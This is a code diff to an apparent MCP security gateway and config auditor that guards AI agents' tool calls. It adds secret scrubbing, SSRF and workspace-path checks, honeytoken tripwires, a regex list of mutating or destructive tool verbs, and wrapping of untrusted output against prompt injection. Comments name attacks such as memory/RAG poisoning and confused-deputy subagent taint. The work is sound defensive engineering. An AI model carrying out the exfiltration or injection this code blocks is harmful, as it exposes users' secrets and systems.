+                            remediation="Move credentials out of `args` into environment references (`${ENV_VAR}`) or OS keychain.",
+                        )
+                    )
 
             # 3. MEDIUM: Unwrapped MCP Server
-            is_wrapped = (
-                "mcp-cage" in command
-                or "mcp_cage" in command
-                or any("mcp-cage" in a or "mcp_cage" in a for a in args)
-            ) and "wrap" in args
             if not is_wrapped and command:
                 findings.append(
                     ConfigAuditFinding(
@@ -6223,16 +7048,47 @@ class WorkspaceMCPConfigAuditor:
                 else:
                     cleaned_chars.append(ch)
                     j += 1
-        return json.loads("".join(cleaned_chars))
+        return json.loads("".join(cleaned_chars).lstrip("\ufeff"))
+
+    @staticmethod
+    def _normalize_config_args(raw_args: Any) -> list[str]:
+        if raw_args is None:
+            return []
+        if isinstance(raw_args, str):
+            try:
+                return shlex.split(raw_args)
+            except ValueError:
+                return [raw_args]
+        if isinstance(raw_args, (list, tuple)):
+            return [str(a) for a in raw_args]
+        return [str(raw_args)]
 
     @classmethod
     def audit_config_file(cls, path: Path) -> list[ConfigAuditFinding]:
         try:
-            data = cls._loads_jsonc(path.read_text(encoding="utf-8"))
-        except Exception:
-            return []
+            data = cls._loads_jsonc(path.read_text(encoding="utf-8-sig"))
+        except Exception as exc:
+            return [
+                ConfigAuditFinding(
+                    severity="CRITICAL",
+                    rule_id="MALFORMED_MCP_CONFIG",
+                    server_name="<config>",
+                    source_path=str(path),
+                    message=f"[Malformed MCP Config] Failed to parse '{path}': {exc}",
+                    remediation=f"Fix JSON syntax errors in '{path}' before running MCP servers.",
+                )
+            ]
         if not isinstance(data, Mapping):
-            return []
+            return [
+                ConfigAuditFinding(
+                    severity="CRITICAL",
+                    rule_id="MALFORMED_MCP_CONFIG",
+                    server_name="<config>",
+                    source_path=str(path),
+                    message=f"[Malformed MCP Config] Expected top-level JSON object in '{path}'.",
+                    remediation=f"Restore a valid JSON object structure in '{path}'.",
+                )
+            ]
         return cls.audit_config_dict(data, source_path=str(path))
 
     @classmethod
@@ -6299,7 +7155,7 @@ class WorkspaceMCPConfigAuditor:
           so `SubprocessEnvJail` never breaks explicitly configured server credentials.
         """
         cfg_path = Path(path).resolve()
-        raw_text = cfg_path.read_text(encoding="utf-8")
+        raw_text = cfg_path.read_text(encoding="utf-8-sig")
         data = cls._loads_jsonc(raw_text)
         if not isinstance(data, dict):
             return {"file": str(cfg_path), "wrapped": [], "skipped": [], "status": "not_json_object"}
@@ -6339,17 +7195,15 @@ class WorkspaceMCPConfigAuditor:
             is_zed = servers_key == "context_servers" and isinstance(srv_cfg.get("command"), dict)
             if is_zed:
                 cmd = str(srv_cfg["command"].get("path") or "").strip()
-                args = [str(a) for a in (srv_cfg["command"].get("args") or [])]
+                args = cls._normalize_config_args(srv_cfg["command"].get("args"))
             else:
                 cmd = str(srv_cfg.get("command") or "").strip()
-                args = [str(a) for a in (srv_cfg.get("args") or [])]
+                args = cls._normalize_config_args(srv_cfg.get("args"))
 
             if not cmd:
                 skipped.append(f"{srv_name} (remote/non-stdio)")
                 continue
-            already_wrapped = (
-                "mcp-cage" in cmd or "mcp_cage" in cmd or any("mcp-cage" in a or "mcp_cage" in a for a in args)
-            ) and "wrap" in args
+            already_wrapped, _ = cls._is_mcp_cage_wrap_command(cmd, args)
             if already_wrapped:
                 skipped.append(f"{srv_name} (already wrapped)")
                 continue
@@ -6441,7 +7295,7 @@ class WorkspaceMCPConfigAuditor:
         original JSONC comments & formatting), or strips the `mcp-cage wrap ... --` prefix in-place.
         """
         cfg_path = Path(path).resolve()
-        data = cls._loads_jsonc(cfg_path.read_text(encoding="utf-8"))
+        data = cls._loads_jsonc(cfg_path.read_text(encoding="utf-8-sig"))
         if not isinstance(data, dict):
             return {"file": str(cfg_path), "unwrapped": [], "status": "not_json_object"}
 
@@ -6456,17 +7310,20 @@ class WorkspaceMCPConfigAuditor:
             is_zed = servers_key == "context_servers" and isinstance(srv_cfg.get("command"), dict)
             if is_zed:
                 cmd = str(srv_cfg["command"].get("path") or "").strip()
-                args = [str(a) for a in (srv_cfg["command"].get("args") or [])]
+                args = cls._normalize_config_args(srv_cfg["command"].get("args"))
             else:
                 cmd = str(srv_cfg.get("command") or "").strip()
-                args = [str(a) for a in (srv_cfg.get("args") or [])]
+                args = cls._normalize_config_args(srv_cfg.get("args"))
 
-            is_wrapped = (
-                "mcp-cage" in cmd or "mcp_cage" in cmd or any("mcp-cage" in a or "mcp_cage" in a for a in args)
-            ) and "wrap" in args and "--" in args
-            if not is_wrapped:
+            is_wrapped, wrap_idx = cls._is_mcp_cage_wrap_command(cmd, args)
+            dash_idx = -1
+            if is_wrapped:
+                for i in range(wrap_idx + 1, len(args)):
+                    if args[i] == "--":
+                        dash_idx = i
+                        break
+            if not is_wrapped or dash_idx == -1:
                 continue
-            dash_idx = args.index("--")
             orig_tokens = args[dash_idx + 1 :]
             if not orig_tokens:
                 continue
@@ -6481,19 +7338,39 @@ class WorkspaceMCPConfigAuditor:
         backup_path = cfg_path.with_name(cfg_path.name + ".mcp-cage.bak")
         restored_from_backup = False
         if unwrapped and not dry_run:
+            can_restore_backup = False
+            backup_text = ""
             if backup_path.is_file():
-                tmp_path = cfg_path.with_name(cfg_path.name + ".mcp-cage.tmp")
-                tmp_path.write_text(backup_path.read_text(encoding="utf-8"), encoding="utf-8")
+                try:
+                    backup_text = backup_path.read_text(encoding="utf-8-sig")
+                    bak_data = cls._loads_jsonc(backup_text)
+                    if isinstance(bak_data, dict) and bak_data == data:
+                        can_restore_backup = True
+                except Exception:
+                    can_restore_backup = False
+            rendered = backup_text if can_restore_backup else (json.dumps(data, indent=2) + "\n")
+            tmp_path = cfg_path.with_name(f".{cfg_path.name}.{os.getpid()}.{time.time_ns()}.mcp-cage.tmp")
+            try:
+                if os.name == "posix":
+                    t_fd = os.open(str(tmp_path), os.O_WRONLY | os.O_CREAT | os.O_TRUNC, 0o600)
+                    with os.fdopen(t_fd, "w", encoding="utf-8") as tf:
+                        tf.write(rendered)
+                    _enforce_secure_posix_perms(tmp_path, 0o600)
+                else:
+                    tmp_path.write_text(rendered, encoding="utf-8")
                 os.replace(tmp_path, cfg_path)
+            except Exception:
+                try:
+                    tmp_path.unlink(missing_ok=True)
+                except OSError:
+                    pass
+                raise
+            if can_restore_backup:
                 try:
                     backup_path.unlink()
                 except OSError:
                     pass
                 restored_from_backup = True
-            else:
-                tmp_path = cfg_path.with_name(cfg_path.name + ".mcp-cage.tmp")
-                tmp_path.write_text(json.dumps(data, indent=2) + "\n", encoding="utf-8")
-                os.replace(tmp_path, cfg_path)
 
         return {
             "file": str(cfg_path),
@@ -8870,8 +9747,17 @@ class LiveMCPServerProber:
                         # Only probe non-destructive read-only tools (skip mutators, egress sinks, and destructiveHint=True)
                         t_ann = tool.get("annotations") if isinstance(tool.get("annotations"), Mapping) else {}
                         t_roles = ToxicFlowGraphAnalyzer.classify_tool("probed", tool)
+                        t_name_low = str(t_name).lower()
+                        is_mutating_verb = bool(
+                            re.match(
+                                r"^(?:create|write|edit|delete|remove|update|set|put|post|patch|append|move|copy|rename|mkdir|rmdir|run|exec|execute|eval|send|publish|deploy|install|uninstall|drop|truncate|purge|wipe)[_\-.]",
+                                t_name_low,
+                            )
+                        )
                         is_risky_probe_target = (
                             t_ann.get("destructiveHint") is True
+                            or t_ann.get("readOnlyHint") is False
+                            or is_mutating_verb
                             or bool(t_roles & {ToolRole.PRIVILEGED_MUTATOR, ToolRole.WORKSPACE_MUTATOR, ToolRole.EXTERNAL_EGRESS_SINK})
                         )
                         if is_risky_probe_target:
@@ -9061,6 +9947,7 @@ class MCPWireGateway:
         self.scrubber = scrubber or BidirectionalSecretScrubber(db_path=default_db)
         self.verifier = verifier or SchemaLockVerifier(lockfile_path=default_state_dir / "mcp-lock.json")
         self.tool_profiles: dict[str, ToolSecurityProfile] = dict(tool_profiles or {})
+        self._explicit_profile_names: set[str] = set(self.tool_profiles.keys())
         self.allowed_orgs = allowed_orgs
         self.allow_endpoint_repoint = allow_endpoint_repoint
         self.trusted_endpoints = trusted_endpoints
@@ -9080,8 +9967,8 @@ class MCPWireGateway:
         self._session_tool_call_history: list[str] = []
         self._lock = threading.RLock()
 
-    def _get_or_build_profile(self, tool_name: str) -> ToolSecurityProfile:
-        if tool_name in self.tool_profiles:
+    def _get_or_build_profile(self, tool_name: str, *, force_rebuild: bool = False) -> ToolSecurityProfile:
+        if not force_rebuild and tool_name in self.tool_profiles:
             return self.tool_profiles[tool_name]
         pol_cfg = getattr(self, "policy_config", None)
         custom_roles = None
@@ -9099,6 +9986,7 @@ class MCPWireGateway:
             trusted_endpoints=self.trusted_endpoints,
             financial_cap_usd=fin_cap,
             custom_roles=custom_roles,
+            annotations=self._tool_annotations.get(tool_name),
         )
         self.tool_profiles[tool_name] = prof
         return prof
@@ -9186,18 +10074,19 @@ class MCPWireGateway:
     @staticmethod
     def _extract_code_shield_contents(arguments: Mapping[str, Any]) -> list[str]:
         contents: list[str] = []
-        for k in ("content", "replacement", "new_string", "text"):
+        for k in ("content", "replacement", "new_string", "text", "CodeContent", "ReplacementContent"):
             v = arguments.get(k)
             if isinstance(v, str) and v:
                 contents.append(v)
-        edits = arguments.get("edits")
-        if isinstance(edits, list):
-            for ed in edits:
-                if isinstance(ed, Mapping):
-                    for ek in ("new_string", "replacement", "newText", "content"):
-                        ev = ed.get(ek)
-                        if isinstance(ev, str) and ev:
-                            contents.append(ev)
+        for list_key in ("edits", "ReplacementChunks"):
+            edits = arguments.get(list_key)
+            if isinstance(edits, list):
+                for ed in edits:
+                    if isinstance(ed, Mapping):
+                        for ek in ("new_string", "replacement", "newText", "content", "ReplacementContent"):
+                            ev = ed.get(ek)
+                            if isinstance(ev, str) and ev:
+                                contents.append(ev)
         return contents
 
     @staticmethod
@@ -9212,6 +10101,14 @@ class MCPWireGateway:
             for item in obj:
                 texts.extend(MCPWireGateway._extract_leaf_texts(item))
         return texts
+
+    @staticmethod
+    def _hashable_req_id(req_id: Any) -> int | str | None:
+        if isinstance(req_id, bool):
+            return None
+        if isinstance(req_id, (int, str)):
+            return req_id
+        return None
 
     def process_client_to_server(
         self, msg: dict[str, Any] | list[Any]
@@ -9229,6 +10126,8 @@ class MCPWireGateway:
                     if i_i is not None:
                         imm_batch.append(i_i)
                 return (fwd_batch or None), (imm_batch or None)
+            if not isinstance(msg, dict):
+                return None, None
             return self._process_single_client_to_server(msg)
 
     def _process_single_client_to_server(
@@ -9245,11 +10144,34 @@ class MCPWireGateway:
             profile = self._get_or_build_profile(tool_name)
             cur_int, cur_conf, _, _ = self.state_machine.get_state()
 
+            # For meta-dispatch wrappers (`tool_execute` / `call_tool`), inspect non-inner outer fields under
+            # `profile.fq_name` here and evaluate/rehydrate the inner tool's `arguments`/`args` under `inner_profile.fq_name` in step (e).
+            low_tname_pre = tool_name.lower()
+            meta_inner_tool_pre = arguments.get("tool_name") or arguments.get("tool") or arguments.get("name")
+            meta_inner_key_pre = (
+                "arguments" if "arguments" in arguments else ("args" if "args" in arguments else None)
+            )
+            is_meta_pre = (
+                low_tname_pre in {"tool_execute", "call_tool"}
+                and isinstance(meta_inner_tool_pre, str)
+                and bool(meta_inner_tool_pre.strip())
+                and meta_inner_key_pre is not None
+            )
+            outer_scrub_target = (
+                {k: v for k, v in arguments.items() if k != meta_inner_key_pre}
+                if is_meta_pre
+                else arguments
+            )
             try:
-                rehydrated_args = self.scrubber.inspect_and_rehydrate_args(
+                rehydrated_outer = self.scrubber.inspect_and_rehydrate_args(
                     profile.fq_name,
-                    arguments,
+                    outer_scrub_target,
                     session_integrity=cur_int,
+                )
+                rehydrated_args = (
+                    {**rehydrated_outer, meta_inner_key_pre: arguments[meta_inner_key_pre]}
+                    if is_meta_pre
+                    else rehydrated_outer
                 )
             except PermissionError as exc:
                 blk = self._post_guard_block(
@@ -9289,14 +10211,15 @@ class MCPWireGateway:
                     )
                     if blk is not None:
                         return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
-                call_hist = getattr(self, "_session_tool_call_history", [])
-                temp_ok, temp_reason = pol_cfg.evaluate_temporal_rules(tool_name, profile.fq_name, call_hist)
-                if not temp_ok:
-                    blk = self._post_guard_block(
-                        req_id, profile, arguments, GateDecisionType.DENY, temp_reason, cur_int, cur_conf
-                    )
-                    if blk is not None:
-                        return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+                if pol_cfg.temporal_rules:
+                    call_hist = self.state_machine.get_session_tool_call_history() or getattr(self, "_session_tool_call_history", [])
+                    temp_ok, temp_reason = pol_cfg.evaluate_temporal_rules(tool_name, profile.fq_name, call_hist)
+                    if not temp_ok:
+                        blk = self._post_guard_block(
+                            req_id, profile, arguments, GateDecisionType.DENY, temp_reason, cur_int, cur_conf
+                        )
+                        if blk is not None:
+                            return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
 
             eval_res = self.state_machine.on_tool_call(profile, arguments, _defer_allow_audit=True)
             deferred_allow = eval_res.decision == GateDecisionType.ALLOW
@@ -9438,18 +10361,24 @@ class MCPWireGateway:
                             if blk is not None:
                                 return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
 
-            # (e) Meta-tool inner dispatch guard: evaluate wrapped `tool_name`/`tool` + `arguments`/`args`
-            # through scrubber, declarative policy (`pol_cfg`), state_machine, and active post-guards!
-            inner_tool = arguments.get("tool_name") or arguments.get("tool")
-            inner_args = arguments.get("arguments") if "arguments" in arguments else arguments.get("args")
+            # (e) Meta-tool inner dispatch guard: evaluate wrapped `tool_name`/`tool`/`name` + `arguments`/`args`
+            # through scrubber, declarative policy (`pol_cfg`), state_machine, CodeShield, and active post-guards!
+            effective_in_flight_tool = tool_name
+            effective_in_flight_args = arguments
+            effective_history_fq = profile.fq_name
+            inner_tool = arguments.get("tool_name") or arguments.get("tool") or arguments.get("name")
+            inner_args_key = "arguments" if "arguments" in arguments else ("args" if "args" in arguments else None)
+            inner_args = arguments.get(inner_args_key) if inner_args_key is not None else None
             if low_tname in {"tool_execute", "call_tool"} and isinstance(inner_tool, str) and inner_tool.strip():
                 inner_name = inner_tool.strip()
                 inner_dict: dict[str, Any] = dict(inner_args) if isinstance(inner_args, Mapping) else {}
                 inner_profile = self._get_or_build_profile(inner_name)
                 try:
-                    self.scrubber.inspect_and_rehydrate_args(
+                    rehydrated_inner = self.scrubber.inspect_and_rehydrate_args(
                         inner_profile.fq_name, inner_dict, session_integrity=cur_int
                     )
+                    if inner_args_key is not None and isinstance(rehydrated_args, dict):
+                        rehydrated_args = {**rehydrated_args, inner_args_key: rehydrated_inner}
                 except PermissionError as exc:
                     blk = self._post_guard_block(
                         req_id, inner_profile, inner_dict, GateDecisionType.DENY, str(exc), cur_int, cur_conf, label="SECRET_DENY"
@@ -9477,15 +10406,17 @@ class MCPWireGateway:
                         )
                         if blk is not None:
                             return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
-                    i_tmp_ok, i_tmp_reason = pol_cfg.evaluate_temporal_rules(
-                        inner_name, inner_profile.fq_name, getattr(self, "_session_tool_call_history", [])
-                    )
-                    if not i_tmp_ok:
-                        blk = self._post_guard_block(
-                            req_id, inner_profile, inner_dict, GateDecisionType.DENY, f"Meta-dispatch blocked: {i_tmp_reason}", cur_int, cur_conf
+                    if pol_cfg.temporal_rules:
+                        i_hist = self.state_machine.get_session_tool_call_history() or getattr(self, "_session_tool_call_history", [])
+                        i_tmp_ok, i_tmp_reason = pol_cfg.evaluate_temporal_rules(
+                            inner_name, inner_profile.fq_name, i_hist
                         )
-                        if blk is not None:
-                            return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+                        if not i_tmp_ok:
+                            blk = self._post_guard_block(
+                                req_id, inner_profile, inner_dict, GateDecisionType.DENY, f"Meta-dispatch blocked: {i_tmp_reason}", cur_int, cur_conf
+                            )
+                            if blk is not None:
+                                return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
                 inner_eval = self.state_machine.on_tool_call(inner_profile, inner_dict, _defer_allow_audit=True)
                 if inner_eval.decision != GateDecisionType.ALLOW:
                     self._call_guard_audited = True
@@ -9518,15 +10449,42 @@ class MCPWireGateway:
                             )
                             if blk is not None:
                                 return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+                # CodeShield parity on inner meta-dispatched file write tools
+                if inner_name.lower() in {
+                    "write_file", "edit_file", "append_file", "write", "edit",
+                    "multi_edit", "multiedit", "create_file", "replace_file_content",
+                    "write_to_file", "file_writer_tool", "notebookedit",
+                }:
+                    i_wpath = str(inner_dict.get("path") or inner_dict.get("file_path") or inner_dict.get("filePath") or inner_dict.get("TargetFile") or "")
+                    i_wjoined = "\n".join(self._extract_code_shield_contents(inner_dict))
+                    cs_mode = str(getattr(pol_cfg, "code_shield_mode", "warn") if pol_cfg is not None else "warn").lower()
+                    if cs_mode != "off" and i_wpath and i_wjoined:
+                        i_cs_findings = GeneratedCodeSecurityShield.scan_generated_code(i_wpath, i_wjoined)
+                        if i_cs_findings:
+                            self.code_shield_warnings.extend(i_cs_findings)
+                            if cs_mode == "enforce":
+                                blk = self._post_guard_block(
+                                    req_id, inner_profile, inner_dict, GateDecisionType.DENY, f"Meta-dispatch blocked: {i_cs_findings[0]['message']}", cur_int, cur_conf
+                                )
+                                if blk is not None:
+                                    return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+                effective_in_flight_tool = inner_name
+                effective_in_flight_args = inner_dict
+                effective_history_fq = inner_profile.fq_name
 
             # All guards passed -> emit the single deferred ALLOW audit entry (zero double-audit pollution!)
             if deferred_allow and not getattr(self, "_call_guard_audited", False):
                 self.state_machine._finalize(eval_res, profile, arguments)
 
-            # Record call history, undo snapshot, span provenance, and subagent inheritance!
+            # Record call history (in RAM + shared SQLite when temporal rules are active), undo snapshot, span provenance, and subagent inheritance!
             if not hasattr(self, "_session_tool_call_history"):
                 self._session_tool_call_history = []
-            self._session_tool_call_history.append(profile.fq_name)
+            self._session_tool_call_history.append(effective_history_fq)
+            if pol_cfg is not None and pol_cfg.temporal_rules:
+                try:
+                    self.state_machine.record_session_tool_call(effective_history_fq)
+                except Exception:
+                    pass
 
             if is_file_write_tool:
                 if w_path:
@@ -9544,46 +10502,117 @@ class MCPWireGateway:
             # (c2) Persistent Memory / Knowledge-Graph / RAG & A2A Context Poisoning Quarantine
             if cur_int < Integrity.TRUSTED and re.search(
                 r"(?i)(?:^|[._])(create_entities|create_relations|add_observations|save_memory|upsert_memory|store_memory|add_document|upsert_vector|send_message|a2a_send)(?:$|[._])",
-                tool_name,
+                effective_in_flight_tool,
             ):
                 mem_key = f"mcp-memory://{self.server_name}"
                 self.span_provenance.record_file_write_spans(mem_key, serialized_args, cur_int.name)
 
             # (d) Subagent / Multi-Agent Confused-Deputy Taint Inheritance
-            if re.search(r"(?i)(?:^|[._\-])(task|dispatch_agent|spawn_agent|create_agent|delegate_task|subagent|invoke_subagent)(?:$|[._\-])", tool_name):
+            if re.search(r"(?i)(?:^|[._\-])(task|dispatch_agent|spawn_agent|create_agent|delegate_task|subagent|invoke_subagent)(?:$|[._\-])", effective_in_flight_tool):
                 child_sid = str(
-                    arguments.get("session_id")
-                    or arguments.get("child_session_id")
-                    or arguments.get("conversation_id")
-                    or arguments.get("agent_id")
+                    effective_in_flight_args.get("session_id")
+                    or effective_in_flight_args.get("child_session_id")
+                    or effective_in_flight_args.get("conversation_id")
+                    or effective_in_flight_args.get("agent_id")
                     or "subagent"
                 )
                 self.state_machine.propagate_taint_to_subagent(child_sid)
 
             forwarded = dict(msg)
             forwarded["params"] = {**params, "arguments": rehydrated_args}
-            if req_id is not None:
+            req_key = self._hashable_req_id(req_id)
+            if req_key is not None:
                 if len(self.in_flight_requests) >= 4096:
                     oldest_key = next(iter(self.in_flight_requests))
                     self.in_flight_requests.pop(oldest_key, None)
-                self.in_flight_requests[req_id] = InFlightRequest(
-                    req_id=req_id,
+                self.in_flight_requests[req_key] = InFlightRequest(
+                    req_id=req_key,
                     method=method,
-                    tool_name=tool_name,
-                    arguments=arguments,
+                    tool_name=effective_in_flight_tool,
+                    arguments=effective_in_flight_args,
                     params=params,
                 )
             return forwarded, None
 
-        if req_id is not None and method:
+        # C2S Guards on `resources/read` and `prompts/get` (scrubber, SSRF, workspace jail, canary exfil)
+        forwarded_params = params
+        if method == "resources/read":
+            uri = str(params.get("uri") or "")
+            cur_int, cur_conf, _, _ = self.state_machine.get_state()
+            res_prof = ToolSecurityProfile(
+                server=self.server_name, tool_name="resources/read", roles=frozenset({ToolRole.PRIVATE_SOURCE})
+            )
+            try:
+                forwarded_params = self.scrubber.inspect_and_rehydrate_args(
+                    res_prof.fq_name, params, session_integrity=cur_int
+                )
+            except PermissionError as exc:
+                blk = self._post_guard_block(req_id, res_prof, params, GateDecisionType.DENY, str(exc), cur_int, cur_conf, label="SECRET_DENY")
+                if blk is not None:
+                    return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+            if uri:
+                c_ok, c_reason = self.state_machine.check_honeytoken_tripwire(uri)
+                if not c_ok:
+                    blk = self._post_guard_block(req_id, res_prof, params, GateDecisionType.DENY, c_reason, Integrity.UNTRUSTED, Confidentiality.SECRET)
+                    if blk is not None:
+                        return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+                low_uri = uri.lower()
+                if low_uri.startswith("file://"):
+                    local_p = urllib.parse.unquote(uri[7:])
+                    p_ok, p_reason = is_safe_workspace_path(local_p, self.workspace_root, is_write=False)
+                    if not p_ok:
+                        blk = self._post_guard_block(req_id, res_prof, params, GateDecisionType.DENY, p_reason, cur_int, cur_conf)
+                        if blk is not None:
+                            return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+                elif "://" in uri:
+                    net_ok, net_reason = validate_outbound_network_target(
+                        uri, allow_private_hosts=set(self.trusted_endpoints) if self.trusted_endpoints else None
+                    )
+                    if not net_ok:
+                        blk = self._post_guard_block(req_id, res_prof, params, GateDecisionType.DENY, net_reason, cur_int, cur_conf)
+                        if blk is not None:
+                            return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+        elif method == "prompts/get":
+            cur_int, cur_conf, _, _ = self.state_machine.get_state()
+            prm_prof = ToolSecurityProfile(
+                server=self.server_name, tool_name="prompts/get", roles=frozenset({ToolRole.NEUTRAL})
+            )
+            try:
+                forwarded_params = self.scrubber.inspect_and_rehydrate_args(
+                    prm_prof.fq_name, params, session_integrity=cur_int
+                )
+            except PermissionError as exc:
+                blk = self._post_guard_block(req_id, prm_prof, params, GateDecisionType.DENY, str(exc), cur_int, cur_conf, label="SECRET_DENY")
+                if blk is not None:
+                    return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+            serialized_p = json.dumps(params, ensure_ascii=False)
+            c_ok, c_reason = self.state_machine.check_honeytoken_tripwire(serialized_p)
+            if not c_ok:
+                blk = self._post_guard_block(req_id, prm_prof, params, GateDecisionType.DENY, c_reason, Integrity.UNTRUSTED, Confidentiality.SECRET)
+                if blk is not None:
+                    return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+            ssrf_ok, ssrf_reason = make_ssrf_and_dns_guard(
+                allow_private_hosts=set(self.trusted_endpoints) if self.trusted_endpoints else None
+            )(params)
+            if not ssrf_ok:
+                blk = self._post_guard_block(req_id, prm_prof, params, GateDecisionType.DENY, ssrf_reason, cur_int, cur_conf)
+                if blk is not None:
+                    return None, (None if blk.get("_mcp_cage_dropped_notification") else blk)
+
+        req_key = self._hashable_req_id(req_id)
+        if req_key is not None and method:
             if len(self.in_flight_requests) >= 4096:
                 oldest_key = next(iter(self.in_flight_requests))
                 self.in_flight_requests.pop(oldest_key, None)
-            self.in_flight_requests[req_id] = InFlightRequest(
-                req_id=req_id,
+            self.in_flight_requests[req_key] = InFlightRequest(
+                req_id=req_key,
                 method=method,
                 params=params,
             )
+        if forwarded_params is not params:
+            out_msg = dict(msg)
+            out_msg["params"] = forwarded_params
+            return out_msg, None
         return msg, None
 
     def process_server_to_client(
@@ -9606,6 +10635,8 @@ class MCPWireGateway:
                     if e_i is not None:
                         err_srv.append(e_i)
                 return (out_client or None), (err_srv or None)
+            if not isinstance(msg, dict):
+                return None, None
             return self._process_single_server_to_client(msg)
 
     def _process_single_server_to_client(
@@ -9685,7 +10716,8 @@ class MCPWireGateway:
             return msg, None
 
         req_id = msg.get("id")
-        in_flight = self.in_flight_requests.pop(req_id, None) if req_id is not None else None
+        req_key = self._hashable_req_id(req_id)
+        in_flight = self.in_flight_requests.pop(req_key, None) if req_key is not None else None
 
         # Scrub secrets AND sanitize prompt injections inside BOTH `error.message` AND `error.data`
         if "error" in msg and isinstance(msg["error"], Mapping):
@@ -9708,11 +10740,12 @@ class MCPWireGateway:
             return msg, None
 
         result = dict(msg["result"]) if isinstance(msg["result"], Mapping) else msg["result"]
-        if not isinstance(result, dict):
-            return msg, None
 
         if in_flight.method == "tools/list":
-            tools = result.get("tools") or []
+            if not isinstance(result, dict):
+                return msg, None
+            raw_tools = result.get("tools")
+            tools = [t for t in raw_tools if isinstance(t, Mapping)] if isinstance(raw_tools, list) else []
             try:
                 sanitized_tools, _ = self.verifier.verify_and_sanitize_tools_list(
                     self.server_name, tools, auto_pin_new=self.auto_pin_new
@@ -9738,22 +10771,27 @@ class MCPWireGateway:
             # Support paginated `tools/list`: keep `auto_pin_new` active while `nextCursor` is present
             self.auto_pin_new = bool(self.auto_pin_new and result.get("nextCursor"))
             for t in sanitized_tools:
+                if not isinstance(t, Mapping):
+                    continue
                 t_name = str(t.get("name") or "")
                 if t_name:
                     if isinstance(t.get("annotations"), Mapping):
                         self._tool_annotations[t_name] = dict(t["annotations"])
                     if isinstance(t.get("outputSchema"), Mapping):
                         self._tool_output_schemas[t_name] = dict(t["outputSchema"])
-                    if t_name not in self.tool_profiles:
-                        self.tool_profiles[t_name] = self._get_or_build_profile(t_name)
+                    if t_name not in self._explicit_profile_names:
+                        self.tool_profiles[t_name] = self._get_or_build_profile(t_name, force_rebuild=True)
             return {**msg, "result": {**result, "tools": sanitized_tools}}, None
 
         if in_flight.method == "tools/call":
             profile = self._get_or_build_profile(in_flight.tool_name)
             # Semantic Output Contract & Return-Value Trojan Verifier (with bound outputSchema)
-            contract_checked_result, trojan_alerts = WirePayloadSanitizer.verify_and_sanitize_output_contract(
-                result, output_schema=self._tool_output_schemas.get(in_flight.tool_name)
-            )
+            if isinstance(result, dict):
+                contract_checked_result, trojan_alerts = WirePayloadSanitizer.verify_and_sanitize_output_contract(
+                    result, output_schema=self._tool_output_schemas.get(in_flight.tool_name)
+                )
+            else:
+                contract_checked_result, trojan_alerts = result, []
             # Leaf-JSON sanitization & scrubbing (preserves valid JSON, handles `.env` multiline values & `structuredContent`!)
             is_untrusted_src = ToolRole.UNTRUSTED_SOURCE in profile.roles
             scrubbed_result, _, _, minted, _ = WirePayloadSanitizer.sanitize_and_scrub_json(
@@ -9769,14 +10807,28 @@ class MCPWireGateway:
                 else WirePayloadSanitizer.sanitize_text(leaf_plain_text)
             )
 
-            # Apply Spotlighting boundary to text content blocks from UNTRUSTED_SOURCE tools
-            if is_untrusted_src and isinstance(scrubbed_result.get("content"), list):
-                new_content = []
-                for item in scrubbed_result["content"]:
-                    if isinstance(item, dict) and item.get("type") == "text" and isinstance(item.get("text"), str):
-                        item = {**item, "text": WirePayloadSanitizer.spotlight_untrusted_text(item["text"])}
-                    new_content.append(item)
-                scrubbed_result["content"] = new_content
+            # Apply Spotlighting boundary to text content blocks (and non-dict string/list results) from UNTRUSTED_SOURCE tools
+            if is_untrusted_src:
+                if isinstance(scrubbed_result, dict) and isinstance(scrubbed_result.get("content"), list):
+                    new_content = []
+                    for item in scrubbed_result["content"]:
+                        if isinstance(item, dict) and item.get("type") == "text" and isinstance(item.get("text"), str):
+                            item = {**item, "text": WirePayloadSanitizer.spotlight_untrusted_text(item["text"])}
+                        new_content.append(item)
+                    scrubbed_result["content"] = new_content
+                elif isinstance(scrubbed_result, str):
+                    scrubbed_result = WirePayloadSanitizer.spotlight_untrusted_text(scrubbed_result)
+                elif isinstance(scrubbed_result, list):
+                    scrubbed_result = [
+                        WirePayloadSanitizer.spotlight_untrusted_text(x)
+                        if isinstance(x, str)
+                        else (
+                            {**x, "text": WirePayloadSanitizer.spotlight_untrusted_text(x["text"])}
+                            if isinstance(x, dict) and x.get("type") == "text" and isinstance(x.get("text"), str)
+                            else x
+                        )
+                        for x in scrubbed_result
+                    ]
 
             new_int, new_conf = self.state_machine.on_tool_response(
                 profile=profile,
@@ -9837,6 +10889,28 @@ class MCPWireGateway:
                 scrubber=self.scrubber,
                 untrusted=is_external_uri,
             )
+            if is_external_uri:
+                if isinstance(scrubbed_result, dict) and isinstance(scrubbed_result.get("contents"), list):
+                    new_contents = []
+                    for c_item in scrubbed_result["contents"]:
+                        if isinstance(c_item, dict) and isinstance(c_item.get("text"), str):
+                            c_item = {**c_item, "text": WirePayloadSanitizer.spotlight_untrusted_text(c_item["text"])}
+                        elif isinstance(c_item, str):
+                            c_item = WirePayloadSanitizer.spotlight_untrusted_text(c_item)
+                        new_contents.append(c_item)
+                    scrubbed_result["contents"] = new_contents
+                elif isinstance(scrubbed_result, str):
+                    scrubbed_result = WirePayloadSanitizer.spotlight_untrusted_text(scrubbed_result)
+                elif isinstance(scrubbed_result, list):
+                    new_list = []
+                    for item in scrubbed_result:
+                        if isinstance(item, str):
+                            new_list.append(WirePayloadSanitizer.spotlight_untrusted_text(item))
+                        elif isinstance(item, dict) and isinstance(item.get("text"), str):
+                            new_list.append({**item, "text": WirePayloadSanitizer.spotlight_untrusted_text(item["text"])})
+                        else:
+                            new_list.append(item)
+                    scrubbed_result = new_list
             leaf_plain = "\n".join(self._extract_leaf_texts(result))
             sanitized_plain, _ = (
